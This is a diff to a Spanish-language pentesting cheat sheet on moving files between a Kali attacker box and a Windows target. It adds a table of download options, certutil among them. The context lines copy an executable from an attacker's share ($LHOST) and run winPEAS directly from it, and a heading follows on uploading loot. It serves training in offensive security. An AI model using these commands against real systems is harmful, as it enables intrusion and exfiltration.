@@ -51,6 +51,15 @@ copy \\$LHOST\share\x.exe C:\temp\x.exe
 \\$LHOST\share\winPEASany.exe                              # ejecutar directo desde el share
 ```
 
+**Opciones:**
+
+| Opción | Origen | Qué hace |
+|--------|--------|----------|
+| `wget -O` / `curl -o` | *output* | nombre del fichero de salida |
+| `certutil -urlcache -split -f` | *force* | descarga un fichero por HTTP en Windows |
+| `Invoke-WebRequest -OutFile` | *IWR* | descarga en PowerShell |
+| `python3 -m http.server` | *module* | levanta un servidor web rápido en Kali |
+
 ## 3. Subir loot a Kali
 
 ```bash
